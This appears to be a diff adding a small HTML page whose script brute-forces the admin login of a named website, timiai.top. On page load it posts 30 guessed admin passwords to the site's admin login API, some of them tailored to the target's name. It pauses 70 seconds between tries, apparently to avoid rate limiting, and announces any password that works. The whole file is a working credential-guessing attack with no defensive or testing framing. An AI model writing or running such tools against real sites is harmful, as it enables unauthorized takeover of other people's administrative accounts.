@@ -1,0 +1,35 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>timi brute force login</title></head>
+<body>
+<pre id="out">start</pre>
+<script>
+const API = "https://timiai.top/api/v1/admin/login";
+const list = [
+  ["admin","admin"],["admin","admin123"],["admin","123456"],["admin","admin888"],
+  ["admin","888888"],["admin","000000"],["admin","12345678"],["admin","admin@123"],
+  ["admin","Admin123"],["admin","timiai123"],["admin","timiai2026"],["admin","timi123456"],
+  ["admin","666666"],["admin","password"],["admin","admin666"],["admin","aa123456"],
+  ["admin","timiai888"],["admin","timi888"],["admin","admin1234"],["admin","111111"],
+  ["admin","timiai@123"],["admin","abc123456"],["admin","dujiao123"],["admin","root"],
+  ["admin","admin@2026"],["admin","timi2026"],["admin","123456789"],["admin","a123456"],
+  ["admin","timiai123456"],["admin","admin520"]
+];
+const out = document.getElementById("out");
+function log(s){ out.textContent += "\n" + s; }
+async function run(){
+  log("run " + new Date().toISOString() + " attempts=" + list.length);
+  for (const [u,p] of list){
+    try {
+      const r = await fetch(API, {method:"POST", headers:{"Content-Type":"application/json"},
+        body: JSON.stringify({username:u, password:p})});
+      const t = (await r.text()).slice(0,300);
+      log(u + "/" + p + " -> " + r.status + " " + t);
+      if (r.ok) { log("*** LOGIN OK: " + u + " / " + p + " ***"); return; }
+    } catch (e) { log(u + "/" + p + " -> ERR " + e.message); }
+    await new Promise(s => setTimeout(s, 70000));
+  }
+  log("DONE (no match)");
+}
+run();
+</script>
+</body></html>
